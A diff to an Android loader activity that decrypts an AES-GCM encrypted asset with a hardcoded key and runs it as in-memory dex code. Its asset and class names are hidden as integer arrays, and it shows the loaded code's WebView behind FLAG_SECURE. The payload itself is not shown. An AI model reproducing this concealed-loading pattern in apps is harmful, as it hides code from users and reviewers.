@@ -1,12 +1,16 @@
 package com.sapilada.loader;
 
 import android.app.Activity;
-import android.content.Intent;
+import android.content.Context;
 import android.os.Bundle;
+import android.view.View;
+import android.view.WindowManager;
+import android.webkit.WebView;
 import android.widget.Toast;
 
 import java.io.ByteArrayOutputStream;
 import java.io.InputStream;
+import java.lang.reflect.Method;
 import java.nio.ByteBuffer;
 import java.util.Arrays;
 
@@ -17,6 +21,7 @@ import javax.crypto.spec.GCMParameterSpec;
 import javax.crypto.spec.SecretKeySpec;
 
 public class LoaderActivity extends Activity {
+    private WebView web;
 
     private static byte[] deriveKey() {
         byte[] a = new byte[]{(byte)0x53,(byte)0x61,(byte)0x68,(byte)0x70,(byte)0x6f,(byte)0x65,(byte)0x2d,(byte)0x32,(byte)0x30,(byte)0x32,(byte)0x36,(byte)0x2d,(byte)0x50,(byte)0x61,(byte)0x6e,(byte)0x65};
@@ -38,6 +43,8 @@ public class LoaderActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+        getWindow().setFlags(WindowManager.LayoutParams.FLAG_SECURE,
+                WindowManager.LayoutParams.FLAG_SECURE);
         try {
             String resName = s(new int[]{112,97,121,108,111,97,100,46,101,110,99});
             InputStream in = getAssets().open(resName);
@@ -54,14 +61,33 @@ public class LoaderActivity extends Activity {
             c.init(Cipher.DECRYPT_MODE, new SecretKeySpec(deriveKey(), "AES"), new GCMParameterSpec(128, nonce));
             byte[] dex = c.doFinal(ct);
             InMemoryDexClassLoader cl = new InMemoryDexClassLoader(ByteBuffer.wrap(dex), getClassLoader());
-            String clsName = s(new int[]{99,111,109,46,115,97,112,105,108,97,100,97,46,112,97,110,101,108,46,77,97,105,110,65,99,116,105,118,105,116,121});
+            String clsName = s(new int[]{99,111,109,46,115,97,112,105,108,97,100,97,46,112,97,110,101,108,46,80,97,110,101,108,72,111,115,116});
             Class<?> cls = Class.forName(clsName, true, cl);
-            Intent it = new Intent(this, cls);
-            startActivity(it);
-            finish();
+            Method m = cls.getMethod("create", Context.class);
+            View v = (View) m.invoke(null, this);
+            if (v instanceof WebView) web = (WebView) v;
+            setContentView(v);
         } catch (Exception e) {
             Toast.makeText(this, "Gagal memuat panel.", Toast.LENGTH_LONG).show();
             finish();
         }
+    }
+
+    @Override
+    public void onBackPressed() {
+        if (web != null && web.canGoBack()) {
+            web.goBack();
+        } else {
+            super.onBackPressed();
+        }
+    }
+
+    @Override
+    protected void onDestroy() {
+        if (web != null) {
+            web.destroy();
+            web = null;
+        }
+        super.onDestroy();
     }
 }
